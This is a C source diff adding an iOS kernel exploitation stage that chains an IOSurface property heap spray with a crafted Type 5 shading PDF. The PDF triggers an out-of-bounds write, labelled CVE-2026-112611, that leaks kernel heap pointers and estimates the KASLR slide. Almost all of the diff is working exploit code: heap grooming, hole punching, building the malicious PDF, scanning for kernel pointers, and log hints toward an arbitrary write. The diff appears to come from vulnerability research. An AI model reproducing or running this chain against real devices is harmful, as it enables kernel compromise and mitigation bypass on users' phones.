@@ -38231,6 +38231,466 @@ static void r548_iosurface_property_spray(void) {
     fflush(stdout);
 }
 
+/* ================================================================
+ * Round 549: Combined IOSurface Spray + Type 5 OOB Write Info Leak
+ * ================================================================
+ * Chains round 548's IOSurface property spray with CVE-2026-112611
+ * overflow to achieve a kernel heap info leak:
+ *
+ * 1. Create IOSurface and spray properties sized for kalloc.256
+ * 2. Free alternating properties to create holes
+ * 3. Render Type 5 PDF with function output mismatch → OOB write
+ *    into an adjacent IOSurface property allocation
+ * 4. Read back ALL properties via IOSurfaceGetValue
+ * 5. Any property whose readback contains non-sentinel data
+ *    reveals kernel heap contents (adjacent allocation metadata,
+ *    freed object pointers, or kernel pointers)
+ *
+ * The overflow writes CGFloat doubles. By choosing C0/C1 values that
+ * encode specific bit patterns when interpreted as doubles, we can
+ * write controlled values OR just clobber the allocation header to
+ * extend a property's readable length.
+ *
+ * Key insight from Ian Beer (Project Zero):
+ *   "By serializing different length CFString and CFData objects as
+ *    IOSurface properties you can exercise quite a lot of control
+ *    over the kernel heap."
+ */
+static void r549_iosurface_oob_infoleak(void) {
+    rlog("=== Round 549: IOSurface + OOB Write Info Leak ===\n");
+    rlog("Goal: Spray IOSurface props into kalloc.256, trigger Type 5 OOB\n");
+    rlog("      write to corrupt adjacent property, read back for kernel ptrs\n\n");
+
+    typedef mach_port_t io_service_t;
+    typedef mach_port_t io_connect_t;
+
+    io_service_t (*p_IOServiceGetMatchingService)(mach_port_t, CFDictionaryRef) =
+        (io_service_t(*)(mach_port_t, CFDictionaryRef))dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+    CFMutableDictionaryRef (*p_IOServiceMatching)(const char *) =
+        (CFMutableDictionaryRef(*)(const char *))dlsym(RTLD_DEFAULT, "IOServiceMatching");
+    kern_return_t (*p_IOServiceOpen)(io_service_t, task_port_t, uint32_t, io_connect_t *) =
+        (kern_return_t(*)(io_service_t, task_port_t, uint32_t, io_connect_t *))dlsym(RTLD_DEFAULT, "IOServiceOpen");
+    kern_return_t (*p_IOServiceClose)(io_connect_t) =
+        (kern_return_t(*)(io_connect_t))dlsym(RTLD_DEFAULT, "IOServiceClose");
+    kern_return_t (*p_IOConnectCallStructMethod)(io_connect_t, uint32_t,
+        const void *, size_t, void *, size_t *) =
+        (kern_return_t(*)(io_connect_t, uint32_t, const void *, size_t, void *, size_t *))
+        dlsym(RTLD_DEFAULT, "IOConnectCallStructMethod");
+
+    if (!p_IOServiceGetMatchingService || !p_IOServiceMatching ||
+        !p_IOServiceOpen || !p_IOServiceClose || !p_IOConnectCallStructMethod) {
+        rlog("  FAIL: IOKit symbols not found\n");
+        rlog("\n=== Round 549 complete ===\n");
+        return;
+    }
+
+    io_service_t svc = p_IOServiceGetMatchingService(0,
+        p_IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) {
+        rlog("  FAIL: IOSurfaceRoot not found\n");
+        rlog("\n=== Round 549 complete ===\n");
+        return;
+    }
+
+    io_connect_t conn = 0;
+    kern_return_t kr = p_IOServiceOpen(svc, mach_task_self(), 0, &conn);
+    if (kr != KERN_SUCCESS || !conn) {
+        rlog("  FAIL: IOServiceOpen returned %#x\n", kr);
+        rlog("\n=== Round 549 complete ===\n");
+        return;
+    }
+    rlog("  IOSurfaceRoot connection: %#x\n", conn);
+
+    /* Create IOSurface */
+    CFMutableDictionaryRef surf_props = CFDictionaryCreateMutable(NULL, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int w = 32, h = 32, bpe = 4, pf = 0x42475241;
+    CFNumberRef wn = CFNumberCreate(NULL, kCFNumberIntType, &w);
+    CFNumberRef hn = CFNumberCreate(NULL, kCFNumberIntType, &h);
+    CFNumberRef bn = CFNumberCreate(NULL, kCFNumberIntType, &bpe);
+    CFNumberRef pfn = CFNumberCreate(NULL, kCFNumberIntType, &pf);
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceWidth"), wn);
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceHeight"), hn);
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfaceBytesPerElement"), bn);
+    CFDictionarySetValue(surf_props, CFSTR("IOSurfacePixelFormat"), pfn);
+
+    CFDataRef xml = CFPropertyListCreateData(kCFAllocatorDefault,
+        (CFPropertyListRef)surf_props, kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+    CFRelease(surf_props); CFRelease(wn); CFRelease(hn); CFRelease(bn); CFRelease(pfn);
+
+    uint32_t surf_id = 0;
+    size_t out_size = sizeof(surf_id);
+    kr = p_IOConnectCallStructMethod(conn, 0,
+        CFDataGetBytePtr(xml), (size_t)CFDataGetLength(xml),
+        &surf_id, &out_size);
+    CFRelease(xml);
+
+    if (kr != KERN_SUCCESS || surf_id == 0) {
+        rlog("  FAIL: Surface creation %#x id=%u\n", kr, surf_id);
+        p_IOServiceClose(conn);
+        rlog("\n=== Round 549 complete ===\n");
+        return;
+    }
+    rlog("  Surface id=%u\n\n", surf_id);
+
+    /* ---- Phase 1: Spray IOSurface properties into kalloc.256 ----
+     *
+     * Type 5 OOB params: VPR=4, ROWS=2, DeviceRGB (3 components)
+     *   color buffer = 4 * 2 * 8 * 3 = 192 bytes → kalloc.256
+     *   NOUT=6 → overflow = 4 * 2 * 8 * 3 = 192 extra bytes
+     *
+     * We spray 200-byte CFData values as IOSurface properties.
+     * With key overhead, these should land in kalloc.256 — same bucket
+     * as the color buffer. */
+
+    #define R549_SPRAY_COUNT  128
+    #define R549_DATA_SIZE    200
+    #define R549_SENTINEL     0xAA
+    #define R549_MAGIC        0x549B0000
+
+    rlog("  Phase 1: Spraying %d IOSurface properties (%d-byte values)...\n",
+         R549_SPRAY_COUNT, R549_DATA_SIZE);
+
+    int spray_ok = 0;
+    uint8_t pattern[R549_DATA_SIZE];
+
+    for (int i = 0; i < R549_SPRAY_COUNT; i++) {
+        memset(pattern, R549_SENTINEL, R549_DATA_SIZE);
+        uint32_t magic = R549_MAGIC | (uint32_t)i;
+        memcpy(pattern + 0, &magic, 4);
+        pattern[4] = (uint8_t)(i & 0xFF);
+
+        char key[48];
+        snprintf(key, sizeof(key), "oob_%03d", i);
+
+        CFMutableDictionaryRef req = CFDictionaryCreateMutable(NULL, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef sid = CFNumberCreate(NULL, kCFNumberIntType, (const int[]){(int)surf_id});
+        CFStringRef kstr = CFStringCreateWithCString(NULL, key, kCFStringEncodingUTF8);
+        CFDataRef val = CFDataCreate(kCFAllocatorDefault, pattern, R549_DATA_SIZE);
+
+        CFDictionarySetValue(req, CFSTR("IOSurfaceID"), sid);
+        CFDictionarySetValue(req, kstr, val);
+
+        CFDataRef req_xml = CFPropertyListCreateData(kCFAllocatorDefault,
+            (CFPropertyListRef)req, kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+        if (req_xml) {
+            size_t dummy = 0;
+            kr = p_IOConnectCallStructMethod(conn, 9,
+                CFDataGetBytePtr(req_xml), (size_t)CFDataGetLength(req_xml),
+                NULL, &dummy);
+            if (kr == KERN_SUCCESS) spray_ok++;
+            CFRelease(req_xml);
+        }
+        CFRelease(req); CFRelease(sid); CFRelease(kstr); CFRelease(val);
+    }
+    rlog("    Sprayed %d / %d properties\n", spray_ok, R549_SPRAY_COUNT);
+
+    /* ---- Phase 2: Free alternating properties to create holes ----
+     * The Type 5 color buffer should land in one of these holes,
+     * adjacent to a surviving property. */
+
+    rlog("  Phase 2: Freeing even-indexed properties to create holes...\n");
+    int freed = 0;
+    for (int i = 0; i < R549_SPRAY_COUNT; i += 2) {
+        char key[48];
+        snprintf(key, sizeof(key), "oob_%03d", i);
+
+        /* Remove property by setting it to empty/null via delete.
+         * IOSurface properties can be deleted by setting key to kCFNull
+         * or via selector 36 (remove_value) on some versions.
+         * Safest: set to minimal CFData to effectively "free" the original. */
+        CFMutableDictionaryRef req = CFDictionaryCreateMutable(NULL, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef sid = CFNumberCreate(NULL, kCFNumberIntType, (const int[]){(int)surf_id});
+        CFStringRef kstr = CFStringCreateWithCString(NULL, key, kCFStringEncodingUTF8);
+
+        /* Set to 1-byte value to trigger realloc of old 200-byte allocation */
+        uint8_t tiny = 0;
+        CFDataRef val = CFDataCreate(kCFAllocatorDefault, &tiny, 1);
+        CFDictionarySetValue(req, CFSTR("IOSurfaceID"), sid);
+        CFDictionarySetValue(req, kstr, val);
+
+        CFDataRef req_xml = CFPropertyListCreateData(kCFAllocatorDefault,
+            (CFPropertyListRef)req, kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+        if (req_xml) {
+            size_t dummy = 0;
+            kr = p_IOConnectCallStructMethod(conn, 9,
+                CFDataGetBytePtr(req_xml), (size_t)CFDataGetLength(req_xml),
+                NULL, &dummy);
+            if (kr == KERN_SUCCESS) freed++;
+            CFRelease(req_xml);
+        }
+        CFRelease(req); CFRelease(sid); CFRelease(kstr); CFRelease(val);
+    }
+    rlog("    Freed %d properties (holes in kalloc.256)\n\n", freed);
+
+    /* ---- Phase 3: Trigger CVE-2026-112611 OOB write ----
+     * Type 5 shading, VPR=4, ROWS=2, DeviceRGB with 6-output Function.
+     * Buffer lands in kalloc.256 hole; overflow writes into adjacent
+     * IOSurface property data. */
+
+    rlog("  Phase 3: Rendering Type 5 PDF with OOB function outputs...\n");
+
+    const int VPR = 4, ROWS = 2, NOUT = 6, N_CS = 3;
+    const int NVERT = VPR * ROWS;
+
+    rlog("    VPR=%d ROWS=%d NOUT=%d → buffer=%d bytes, overflow=%d bytes\n",
+         VPR, ROWS, NOUT,
+         NVERT * (int)sizeof(double) * N_CS,
+         NVERT * (int)sizeof(double) * (NOUT - N_CS));
+
+    /* Mesh stream: x (8-bit), y (8-bit), color-input (8-bit) per vertex */
+    uint8_t mesh[NVERT * 3];
+    for (int v = 0; v < NVERT; v++) {
+        mesh[v * 3 + 0] = (uint8_t)(10 + (v % VPR) * 60);
+        mesh[v * 3 + 1] = (uint8_t)(10 + (v / VPR) * 100);
+        mesh[v * 3 + 2] = (uint8_t)(v * 31);
+    }
+    int mesh_len = NVERT * 3;
+
+    /* C0/C1 arrays: 6 output values.
+     * First 3 (legit color) are small. Last 3 (overflow) encode
+     * distinguishable doubles so we can identify them in readback. */
+    char c0_str[256], c1_str[256];
+    snprintf(c0_str, sizeof(c0_str), "0.1 0.2 0.3 0.549001 0.549002 0.549003");
+    snprintf(c1_str, sizeof(c1_str), "0.9 0.8 0.7 0.549004 0.549005 0.549006");
+
+    size_t pdf_cap = 4096 + (size_t)mesh_len;
+    char *pdf = (char *)malloc(pdf_cap);
+    int pl = 0;
+
+    pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "%%PDF-1.7\n%%\xe2\xe3\xcf\xd3\n");
+    int o1 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n");
+    int o2 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "2 0 obj\n<< /Type /Pages /Kids [3 0 R] /Count 1 >>\nendobj\n");
+    int o3 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "3 0 obj\n<< /Type /Page /Parent 2 0 R "
+        "/MediaBox [0 0 612 792] /Contents 5 0 R /Resources << /Shading << /Sh0 4 0 R >> >> >>\nendobj\n");
+    int o4 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "4 0 obj\n<< /ShadingType 5 /ColorSpace /DeviceRGB\n"
+        "   /BitsPerCoordinate 8 /BitsPerComponent 8\n"
+        "   /VerticesPerRow %d\n"
+        "   /Decode [0 255 0 255 0 1]\n"
+        "   /Function << /FunctionType 2 /Domain [0 1]\n"
+        "                /C0 [%s]\n"
+        "                /C1 [%s]\n"
+        "                /N 1 /Range [%s] >>\n"
+        "   /Length %d\n>>\nstream\n",
+        VPR, c0_str, c1_str,
+        "0 1 0 1 0 1 0 1 0 1 0 1",
+        mesh_len);
+    memcpy(pdf + pl, mesh, (size_t)mesh_len); pl += mesh_len;
+    pl += snprintf(pdf + pl, pdf_cap - (size_t)pl, "\nendstream\nendobj\n");
+    int o5 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "5 0 obj\n<< /Length 14 >>\nstream\n/Sh0 sh\nQ\nendstream\nendobj\n");
+
+    int xref_off = pl;
+    pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "xref\n0 6\n0000000000 65535 f \n");
+    pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "%010d 00000 n \n%010d 00000 n \n%010d 00000 n \n%010d 00000 n \n%010d 00000 n \n",
+        o1, o2, o3, o4, o5);
+    pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "trailer\n<< /Size 6 /Root 1 0 R >>\nstartxref\n%d\n%%%%EOF\n", xref_off);
+
+    rlog("    PDF size: %d bytes\n", pl);
+
+    /* Render via CGPDFDocument */
+    CFDataRef pdf_data = CFDataCreate(kCFAllocatorDefault, (const UInt8 *)pdf, (CFIndex)pl);
+    free(pdf);
+
+    CGDataProviderRef provider = CGDataProviderCreateWithCFData(pdf_data);
+    CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(provider);
+
+    if (doc) {
+        CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+        if (page) {
+            CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+            CGContextRef ctx = CGBitmapContextCreate(NULL, 64, 64, 8, 64 * 4,
+                cs, kCGImageAlphaPremultipliedLast);
+            if (ctx) {
+                rlog("    Rendering (OOB write should trigger now)...\n");
+                CGContextDrawPDFPage(ctx, page);
+                rlog("    Render complete — no crash\n");
+                CGContextRelease(ctx);
+            }
+            CGColorSpaceRelease(cs);
+        }
+        CGPDFDocumentRelease(doc);
+    } else {
+        rlog("    FAIL: CGPDFDocumentCreateWithProvider returned NULL\n");
+    }
+
+    CGDataProviderRelease(provider);
+    CFRelease(pdf_data);
+
+    /* ---- Phase 4: Read back ALL surviving odd-indexed properties ----
+     * If the OOB write landed adjacent to one of our properties, its
+     * backing data will contain overflow bytes instead of our sentinel. */
+
+    rlog("\n  Phase 4: Reading back surviving properties for corruption...\n");
+
+    int intact = 0, corrupted = 0, failed = 0;
+    int kptr_found = 0;
+    uint64_t best_kptr = 0;
+
+    for (int i = 1; i < R549_SPRAY_COUNT; i += 2) {
+        char key[48];
+        snprintf(key, sizeof(key), "oob_%03d", i);
+
+        CFMutableDictionaryRef req = CFDictionaryCreateMutable(NULL, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef sid = CFNumberCreate(NULL, kCFNumberIntType, (const int[]){(int)surf_id});
+        CFStringRef kstr = CFStringCreateWithCString(NULL, key, kCFStringEncodingUTF8);
+        CFDictionarySetValue(req, CFSTR("IOSurfaceID"), sid);
+        CFDictionarySetValue(req, CFSTR("IOSurfacePropertyKey"), kstr);
+
+        CFDataRef req_xml = CFPropertyListCreateData(kCFAllocatorDefault,
+            (CFPropertyListRef)req, kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+
+        if (req_xml) {
+            uint8_t outbuf[2048];
+            size_t outsz = sizeof(outbuf);
+            kr = p_IOConnectCallStructMethod(conn, 10,
+                CFDataGetBytePtr(req_xml), (size_t)CFDataGetLength(req_xml),
+                outbuf, &outsz);
+
+            if (kr == KERN_SUCCESS && outsz > 0) {
+                CFDataRef resp_data = CFDataCreate(kCFAllocatorDefault, outbuf, (CFIndex)outsz);
+                if (resp_data) {
+                    CFPropertyListRef plist = CFPropertyListCreateWithData(
+                        kCFAllocatorDefault, resp_data, 0, NULL, NULL);
+                    if (plist && CFGetTypeID(plist) == CFDictionaryGetTypeID()) {
+                        CFDataRef val = (CFDataRef)CFDictionaryGetValue(
+                            (CFDictionaryRef)plist, kstr);
+                        if (val && CFGetTypeID(val) == CFDataGetTypeID()) {
+                            const UInt8 *bytes = CFDataGetBytePtr(val);
+                            CFIndex len = CFDataGetLength(val);
+
+                            /* Check magic */
+                            uint32_t magic = 0;
+                            if (len >= 4) memcpy(&magic, bytes, 4);
+                            uint32_t expected = R549_MAGIC | (uint32_t)i;
+
+                            if (magic != expected) {
+                                corrupted++;
+                                rlog("    *** CORRUPTED prop %d: magic=0x%08x expected=0x%08x len=%ld ***\n",
+                                     i, magic, expected, (long)len);
+
+                                /* Dump first 128 bytes looking for kernel pointers */
+                                rlog("      hex dump:");
+                                for (CFIndex off = 0; off < len && off < 128; off += 8) {
+                                    uint64_t qw = 0;
+                                    size_t cp = (size_t)(len - off);
+                                    if (cp > 8) cp = 8;
+                                    memcpy(&qw, bytes + off, cp);
+                                    if (off % 32 == 0) rlog("\n        +%03ld:", (long)off);
+                                    rlog(" %016llx", (unsigned long long)qw);
+
+                                    /* Check for kernel pointer range */
+                                    uint64_t stripped = qw & 0x00FFFFFFFFFFFFFF;
+                                    if (stripped >= 0x00FFFFF007004000ULL &&
+                                        stripped <= 0x00FFFFFFFBFFFFFFULL) {
+                                        rlog(" ← *** KPTR ***");
+                                        kptr_found++;
+                                        best_kptr = qw;
+                                    }
+                                }
+                                rlog("\n");
+
+                                /* Also scan as doubles for our overflow signature */
+                                if (len >= 8) {
+                                    rlog("      double decode:");
+                                    for (CFIndex off = 0; off < len && off < 64; off += 8) {
+                                        double dv = 0;
+                                        memcpy(&dv, bytes + off, 8);
+                                        if (dv > 0.549 && dv < 0.55) {
+                                            rlog(" [+%ld]=%.6f(OOB!)", (long)off, dv);
+                                        }
+                                    }
+                                    rlog("\n");
+                                }
+                            } else {
+                                /* Magic intact — check for overflow past sentinel region */
+                                int has_oob = 0;
+                                for (CFIndex off = 5; off < len; off++) {
+                                    if (bytes[off] != R549_SENTINEL &&
+                                        bytes[off] != (uint8_t)(i & 0xFF)) {
+                                        has_oob = 1;
+                                        break;
+                                    }
+                                }
+                                if (has_oob && len > R549_DATA_SIZE) {
+                                    rlog("    prop %d: sentinel intact but extra data detected (len=%ld)\n",
+                                         i, (long)len);
+                                    corrupted++;
+                                } else {
+                                    intact++;
+                                }
+                            }
+                        } else {
+                            failed++;
+                        }
+                        if (plist) CFRelease(plist);
+                    } else {
+                        failed++;
+                        if (plist) CFRelease(plist);
+                    }
+                    CFRelease(resp_data);
+                }
+            } else {
+                failed++;
+            }
+            CFRelease(req_xml);
+        }
+        CFRelease(req); CFRelease(sid); CFRelease(kstr);
+    }
+
+    rlog("\n  === Results ===\n");
+    rlog("    Intact:    %d\n", intact);
+    rlog("    Corrupted: %d\n", corrupted);
+    rlog("    Failed:    %d\n", failed);
+    rlog("    Kernel ptrs found: %d\n", kptr_found);
+
+    if (kptr_found > 0) {
+        uint64_t stripped = best_kptr & 0x00FFFFFFFFFFFFFF;
+        uint64_t slide = stripped - 0xFFFFFFF007004000ULL;
+        slide &= ~0x1FFFFFULL;
+        rlog("\n  *** KERNEL POINTER FOUND: 0x%016llx ***\n",
+             (unsigned long long)best_kptr);
+        rlog("  PAC-stripped: 0x%016llx\n", (unsigned long long)stripped);
+        rlog("  Estimated KASLR slide: 0x%llx\n", (unsigned long long)slide);
+        if (slide < 0x4000000ULL) {
+            rlog("  *** KASLR BYPASS ACHIEVED ***\n");
+        }
+    } else if (corrupted > 0) {
+        rlog("\n  Properties corrupted but no kernel pointers found.\n");
+        rlog("  The overflow data is from our C0/C1 function outputs.\n");
+        rlog("  *** OOB WRITE INTO IOSURFACE PROPERTIES CONFIRMED ***\n");
+        rlog("  Next: adjust spray timing or use this for arbitrary write.\n");
+    } else {
+        rlog("\n  No corruption detected. Possible causes:\n");
+        rlog("  1. Color buffer did not land adjacent to spray objects\n");
+        rlog("  2. Need more spray density or different bucket targeting\n");
+        rlog("  3. iOS 27.1 libmalloc uses different zone for CGFloat buffers\n");
+        rlog("  Try: increase spray count, try different VPR for different buckets\n");
+    }
+
+    /* Cleanup */
+    {
+        uint32_t rel_id = surf_id;
+        size_t dummy = 0;
+        p_IOConnectCallStructMethod(conn, 1, &rel_id, sizeof(rel_id), NULL, &dummy);
+    }
+    p_IOServiceClose(conn);
+
+    rlog("\n=== Round 549 complete ===\n");
+    fflush(stdout);
+}
+
 static void r999_diagnostic_suite(void) {
     rlog("=== Round 999: Full Diagnostic Suite ===\n");
     rlog("Running all safe diagnostic rounds in optimal order\n");
@@ -109740,6 +110200,12 @@ new_modes:
             rlog("*** rounds=999: Full diagnostic suite (all safe rounds) ***\n\n");
             fflush(stdout);
             r999_diagnostic_suite();
+            goto done;
+        }
+        if (rounds == 549) {
+            rlog("*** rounds=549: IOSurface + OOB write info leak chain ***\n\n");
+            fflush(stdout);
+            r549_iosurface_oob_infoleak();
             goto done;
         }
         if (rounds == 548) {
